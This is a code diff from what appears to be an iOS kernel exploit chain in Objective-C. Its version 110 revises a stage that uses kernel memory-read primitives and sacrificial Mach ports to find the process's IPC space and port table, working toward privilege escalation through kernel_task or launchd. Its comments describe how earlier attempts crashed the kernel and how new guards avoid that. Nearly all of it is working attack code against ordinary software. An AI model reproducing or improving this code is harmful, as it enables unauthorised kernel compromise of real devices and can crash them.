@@ -1646,13 +1646,12 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         @"B1 SKIP scratch test (v89: proven 5x, saves ~6 ops) scratch=%#llx",
         scratch]];
 
-    // v109: B1b — locate the port table via the sacrificial entries AT their index
-    // v108 taught two things: (a) the sacrificial port names are LARGE indices
-    // (5815, 4267), so reading the first 16 entries of a table was useless;
-    // (b) cand0/cand1 are PORTS (kobject at +0x30/+0x38) and cand2 is a queue —
-    // none of them is the space.  port+0x58 and the port tail beyond +0x60 were
-    // never read.  New test: read the entry AT T + sacIdx*16 and require a live
-    // port object there for BOTH sacrificial ports.  Small reads only (ANE budget).
+    // v110: B1b — find the space by its signature, bound the index before reading
+    // v109 died on a READ: it computed T + sacIdx*16 with sacIdx=161875 on a base
+    // that was a list head, i.e. an unmapped address -> kernel fault -> reboot.
+    // Two guards: (1) identify the space by its ipc_space signature (a power-of-2
+    // table size + a table pointer), (2) bound the index with the table size and
+    // validate the first entries before reading the target entry.
     BOOL escalated = NO;
     BOOL heapWriteOK = YES;
     uint64_t selfPort = 0, ipcSpace = 0, ipcTable = 0;
@@ -1662,7 +1661,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
     uint32_t freeIeBits = 0;
     uint64_t taskAddr = 0;
     int b1bOps = 0;
-    const int B1B_BUDGET = 24;
+    const int B1B_BUDGET = 22;
 
     if (p && [self chainLooksLikeKernelPointer:myUcred] && krw_is_f2b_available()) {
 
@@ -1670,7 +1669,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         krw_kreadbuf(myProcRo + 0x08, &taskAddr, sizeof(taskAddr));
         b1bOps++;
         [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC v109 task=%#llx procRo=%#llx ops=%d",
+            @"B1b_SYNC v110 task=%#llx procRo=%#llx ops=%d",
             taskAddr, myProcRo, b1bOps]];
         if (![self chainLooksLikeKernelPointer:taskAddr]) {
             [self writeRunLog:@"B1b ABORT bad task"];
@@ -1687,15 +1686,17 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             goto b1b_done;
         }
 
-        // ===== S3: port 0x00..0xA0 -> collect space candidates =====
-        uint64_t cands[8];
-        const char *candNames[8];
-        int nCands = 0;
+        // ===== S3: port 0xA0 -> the remaining ip_receiver candidates =====
+        uint64_t cand30 = 0, cand50 = 0, cand60 = 0, cand68 = 0;
         {
             uint8_t portBuf[0xA0];
             memset(portBuf, 0, sizeof(portBuf));
             krw_kreadbuf(selfPort, portBuf, sizeof(portBuf));
             b1bOps++;
+            memcpy(&cand30, portBuf + 0x30, 8);
+            memcpy(&cand50, portBuf + 0x50, 8);
+            memcpy(&cand60, portBuf + 0x60, 8);
+            memcpy(&cand68, portBuf + 0x68, 8);
             [self writeRunLog:[NSString stringWithFormat:
                 @"S3_PORT port=%#llx ops=%d", selfPort, b1bOps]];
             for (int off = 0; off < 0xA0; off += 8) {
@@ -1706,62 +1707,42 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 [self writeRunLog:[NSString stringWithFormat:
                     @"S3_PORT +%#x=%#llx%@", off, val, tag]];
             }
-            static const int offs[8] = {0x58, 0x60, 0x68, 0x70, 0x50, 0x30, 0x78, 0x80};
-            for (int i = 0; i < 8 && nCands < 8; i++) {
-                uint64_t v;
-                memcpy(&v, portBuf + offs[i], 8);
-                if (![self chainLooksLikeKernelPointer:v]) continue;
-                if (v == taskAddr || v == selfPort || v == p) continue;
-                cands[nCands] = v;
-                candNames[nCands] = (offs[i] == 0x58) ? "port+0x58"
-                    : (offs[i] == 0x50) ? "port+0x50"
-                    : (offs[i] == 0x30) ? "port+0x30"
-                    : "port+tail";
-                nCands++;
-            }
-            [self writeRunLog:[NSString stringWithFormat:@"S3_CANDS n=%d", nCands]];
-            for (int i = 0; i < nCands; i++)
-                [self writeRunLog:[NSString stringWithFormat:
-                    @"S3_CAND[%d] %s=%#llx", i, candNames[i], cands[i]]];
-        }
-        if (nCands == 0) {
-            [self writeRunLog:@"S3 ABORT no kptr candidates in port"];
-            goto b1b_done;
         }
 
         // ===== S4: two sacrificial ports =====
         mach_port_name_t sacName[2] = {0, 0};
-        uint32_t sacIdx[2] = {0, 0};
         int sacCount = 0;
         for (int i = 0; i < 2; i++) {
             kern_return_t akr = mach_port_allocate(mach_task_self(),
                 MACH_PORT_RIGHT_RECEIVE, &sacName[i]);
             [self writeRunLog:[NSString stringWithFormat:
                 @"S4_ALLOC[%d] kr=%d name=%#010x", i, akr, sacName[i]]];
-            if (akr == KERN_SUCCESS) {
-                sacIdx[i] = (uint32_t)(sacName[i] & 0x00FFFFFF);
-                sacCount++;
-            }
+            if (akr == KERN_SUCCESS) sacCount++;
         }
         if (sacCount < 2) {
             [self writeRunLog:@"S4 ABORT could not allocate 2 sacrificial ports"];
             goto b1b_done;
         }
-        [self writeRunLog:[NSString stringWithFormat:
-            @"S4_IDX sac0=%#010x idx0=%u sac1=%#010x idx1=%u",
-            sacName[0], sacIdx[0], sacName[1], sacIdx[1]]];
 
-        // ===== S5: find the table whose entry[sacIdx] holds a live port =====
-        for (int ci = 0; ci < nCands && !ipcTable; ci++) {
+        // ===== S5: find the space by its ipc_space signature =====
+        uint64_t cands[4] = {cand50, cand60, cand30, cand68};
+        const char *candNames[4] = {"port+0x50", "port+0x60", "port+0x30", "port+0x68"};
+        uint32_t tblSize = 0;
+        for (int ci = 0; ci < 4 && !ipcTable; ci++) {
             uint64_t C = cands[ci];
-            if (b1bOps > B1B_BUDGET - 8) {
+            if (![self chainLooksLikeKernelPointer:C]) {
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S5_SKIP cand%d(%s)=%#llx not a kptr", ci, candNames[ci], C]];
+                continue;
+            }
+            if (b1bOps > B1B_BUDGET - 10) {
                 [self writeRunLog:[NSString stringWithFormat:
                     @"S5_STOP budget ops=%d", b1bOps]];
                 break;
             }
-            uint8_t spaceBuf[0x40];
-            memset(spaceBuf, 0, sizeof(spaceBuf));
-            if (krw_kreadbuf(C, spaceBuf, sizeof(spaceBuf)) != KRWStatusOK) {
+            uint8_t sbuf[0x40];
+            memset(sbuf, 0, sizeof(sbuf));
+            if (krw_kreadbuf(C, sbuf, sizeof(sbuf)) != KRWStatusOK) {
                 [self writeRunLog:[NSString stringWithFormat:
                     @"S5_READFAIL cand%d(%s)=%#llx", ci, candNames[ci], C]];
                 b1bOps++;
@@ -1772,74 +1753,121 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 @"S5_SPACE cand%d(%s)=%#llx ops=%d", ci, candNames[ci], C, b1bOps]];
             for (int soff = 0; soff < 0x40; soff += 8) {
                 uint64_t v;
-                memcpy(&v, spaceBuf + soff, 8);
-                if (v)
-                    [self writeRunLog:[NSString stringWithFormat:
-                        @"S5_SPACE +%#x=%#llx%@", soff, v,
-                        [self chainLooksLikeKernelPointer:v] ? @" kptr" : @""]];
-            }
-            int tblTried = 0;
-            for (int soff = 0x08; soff < 0x40 && tblTried < 2; soff += 8) {
-                uint64_t T;
-                memcpy(&T, spaceBuf + soff, 8);
-                if (![self chainLooksLikeKernelPointer:T] || T == C
-                    || T == taskAddr || T == p) continue;
-                tblTried++;
-                uint64_t e0obj = 0, e1obj = 0;
-                uint32_t e0bits = 0, e1bits = 0, e0idx = 0, e1idx = 0;
-                uint64_t a0 = T + (uint64_t)sacIdx[0] * 16;
-                uint64_t a1 = T + (uint64_t)sacIdx[1] * 16;
-                uint8_t eb[16];
-                memset(eb, 0, sizeof(eb));
-                if (krw_kreadbuf(a0, eb, sizeof(eb)) != KRWStatusOK) {
-                    [self writeRunLog:[NSString stringWithFormat:
-                        @"S5_EFAIL space+%#x=%#llx a0=%#llx", soff, T, a0]];
-                    b1bOps++;
-                    continue;
-                }
-                b1bOps++;
-                memcpy(&e0obj, eb, 8);
-                memcpy(&e0bits, eb + 8, 4);
-                memcpy(&e0idx, eb + 12, 4);
-                memset(eb, 0, sizeof(eb));
-                if (krw_kreadbuf(a1, eb, sizeof(eb)) != KRWStatusOK) {
-                    [self writeRunLog:[NSString stringWithFormat:
-                        @"S5_EFAIL space+%#x=%#llx a1=%#llx", soff, T, a1]];
-                    b1bOps++;
-                    continue;
-                }
-                b1bOps++;
-                memcpy(&e1obj, eb, 8);
-                memcpy(&e1bits, eb + 8, 4);
-                memcpy(&e1idx, eb + 12, 4);
+                memcpy(&v, sbuf + soff, 8);
                 [self writeRunLog:[NSString stringWithFormat:
-                    @"S5_ENT space+%#x=%#llx sac0(@%#llx obj=%#llx bits=%#010x idx=%#x) "
-                    @"sac1(@%#llx obj=%#llx bits=%#010x idx=%#x) ops=%d",
-                    soff, T, a0, e0obj, e0bits, e0idx, a1, e1obj, e1bits, e1idx, b1bOps]];
-                BOOL sacOK = ([self chainLooksLikeKernelPointer:e0obj]
-                    && [self chainLooksLikeKernelPointer:e1obj]
-                    && e0bits != 0 && e1bits != 0);
-                if (sacOK) {
-                    ipcSpace = C;
-                    ipcTable = T;
-                    freeIdx = (int)sacIdx[0];
-                    freeEntryAddr = a0;
-                    [self writeRunLog:[NSString stringWithFormat:
-                        @"S5_HIT space=%#llx (%s) table=%#llx (space+%#x) "
-                        @"entry=%#llx idx=%d",
-                        ipcSpace, candNames[ci], ipcTable, soff,
-                        freeEntryAddr, freeIdx]];
+                    @"S5_SPACE +%#x=%#llx%@", soff, v,
+                    [self chainLooksLikeKernelPointer:v] ? @" kptr" : @""]];
+            }
+            // Cherche une taille de table (puissance de 2) dans les champs 32 bits.
+            uint32_t sizeCand = 0;
+            int sizeOff = -1;
+            for (int o = 0x08; o <= 0x20; o += 4) {
+                uint32_t u;
+                memcpy(&u, sbuf + o, 4);
+                if (u >= 16 && u <= (1u << 24) && (u & (u - 1)) == 0) {
+                    sizeCand = u;
+                    sizeOff = o;
                     break;
                 }
-                [self writeRunLog:[NSString stringWithFormat:
-                    @"S5_REJECT e0kptr=%d e1kptr=%d e0bits=%d e1bits=%d",
-                    [self chainLooksLikeKernelPointer:e0obj] ? 1 : 0,
-                    [self chainLooksLikeKernelPointer:e1obj] ? 1 : 0,
-                    e0bits != 0 ? 1 : 0, e1bits != 0 ? 1 : 0]];
             }
+            if (!sizeCand) {
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S5_NOSIZE cand%d(%s) no power-of-2 table size in +0x08..+0x20",
+                    ci, candNames[ci]]];
+                continue;
+            }
+            // Le pointeur de table suit le champ taille (ou est juste apres).
+            uint64_t T = 0;
+            for (int o = sizeOff + 4; o <= 0x38; o += 8) {
+                uint64_t v;
+                memcpy(&v, sbuf + o, 8);
+                if ([self chainLooksLikeKernelPointer:v] && v != C) { T = v; break; }
+            }
+            [self writeRunLog:[NSString stringWithFormat:
+                @"S5_SIZE cand%d size=%#x @+%#x table=%#llx",
+                ci, sizeCand, sizeOff, T]];
+            if (!T) {
+                [self writeRunLog:@"S5_NOTABLE no table pointer after the size field"];
+                continue;
+            }
+            // Valide les 4 premieres entrees AVANT de lire l'entree cible.
+            uint8_t tb[0x40];
+            memset(tb, 0, sizeof(tb));
+            if (krw_kreadbuf(T, tb, sizeof(tb)) != KRWStatusOK) {
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S5_TBLFAIL table=%#llx", T]];
+                b1bOps++;
+                continue;
+            }
+            b1bOps++;
+            int good = 0;
+            for (int e = 0; e < 4; e++) {
+                uint64_t eo; uint32_t eb, ei;
+                memcpy(&eo, tb + e * 16, 8);
+                memcpy(&eb, tb + e * 16 + 8, 4);
+                memcpy(&ei, tb + e * 16 + 12, 4);
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S5_E[%d] obj=%#llx bits=%#010x idx=%#x", e, eo, eb, ei]];
+                BOOL ok = (eo == 0 || [self chainLooksLikeKernelPointer:eo])
+                    && eb < 0x01000000 && ei < 0x10000;
+                if (ok) good++;
+            }
+            if (good < 3) {
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S5_REJECT table=%#llx good=%d/4", T, good]];
+                continue;
+            }
+            // Index borne par la taille : l'offset reste dans le tableau.
+            uint32_t idx0 = (uint32_t)(sacName[0] & (sizeCand - 1));
+            uint32_t idx1 = (uint32_t)(sacName[1] & (sizeCand - 1));
+            uint64_t a0 = T + (uint64_t)idx0 * 16;
+            uint64_t a1 = T + (uint64_t)idx1 * 16;
+            uint8_t eb0[16], eb1[16];
+            memset(eb0, 0, sizeof(eb0));
+            memset(eb1, 0, sizeof(eb1));
+            if (krw_kreadbuf(a0, eb0, sizeof(eb0)) != KRWStatusOK) {
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S5_EFAIL a0=%#llx", a0]];
+                b1bOps++;
+                continue;
+            }
+            b1bOps++;
+            if (krw_kreadbuf(a1, eb1, sizeof(eb1)) != KRWStatusOK) {
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S5_EFAIL a1=%#llx", a1]];
+                b1bOps++;
+                continue;
+            }
+            b1bOps++;
+            uint64_t o0, o1; uint32_t b0, b1, i0, i1;
+            memcpy(&o0, eb0, 8); memcpy(&b0, eb0 + 8, 4); memcpy(&i0, eb0 + 12, 4);
+            memcpy(&o1, eb1, 8); memcpy(&b1, eb1 + 8, 4); memcpy(&i1, eb1 + 12, 4);
+            [self writeRunLog:[NSString stringWithFormat:
+                @"S5_ENT size=%#x sac0(name=%#010x idx=%u @%#llx obj=%#llx bits=%#010x idx=%#x) "
+                @"sac1(name=%#010x idx=%u @%#llx obj=%#llx bits=%#010x idx=%#x) ops=%d",
+                sizeCand, sacName[0], idx0, a0, o0, b0, i0,
+                sacName[1], idx1, a1, o1, b1, i1, b1bOps]];
+            BOOL sacOK = ([self chainLooksLikeKernelPointer:o0]
+                && [self chainLooksLikeKernelPointer:o1] && b0 != 0 && b1 != 0);
+            if (!sacOK) {
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S5_REJECT sac0kptr=%d sac1kptr=%d b0=%d b1=%d",
+                    [self chainLooksLikeKernelPointer:o0] ? 1 : 0,
+                    [self chainLooksLikeKernelPointer:o1] ? 1 : 0,
+                    b0 != 0 ? 1 : 0, b1 != 0 ? 1 : 0]];
+                continue;
+            }
+            ipcSpace = C;
+            ipcTable = T;
+            tblSize = sizeCand;
+            freeIdx = (int)idx0;
+            freeEntryAddr = a0;
+            [self writeRunLog:[NSString stringWithFormat:
+                @"S5_HIT space=%#llx (%s) table=%#llx size=%#x entry=%#llx idx=%d",
+                ipcSpace, candNames[ci], ipcTable, tblSize, freeEntryAddr, freeIdx]];
         }
         if (!ipcTable) {
-            [self writeRunLog:@"S5 ABORT no table holds the sacrificial entries"];
+            [self writeRunLog:@"S5 ABORT no candidate space passed the signature + entry test"];
             goto b1b_done;
         }
 
@@ -1951,7 +1979,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         [self writeRunLog:@"B1b_SYNC SKIP no proc/ucred or no f2b"];
     }
     [self append:[NSString stringWithFormat:
-        @"B1b v109: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
+        @"B1b v110: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
         ipcSpace, ipcTable, freeIdx, launchdPort, b1bOps]];
 
     // B2: Choose escalation target (kernel_task PID 0 preferred, launchd PID 1 fallback)
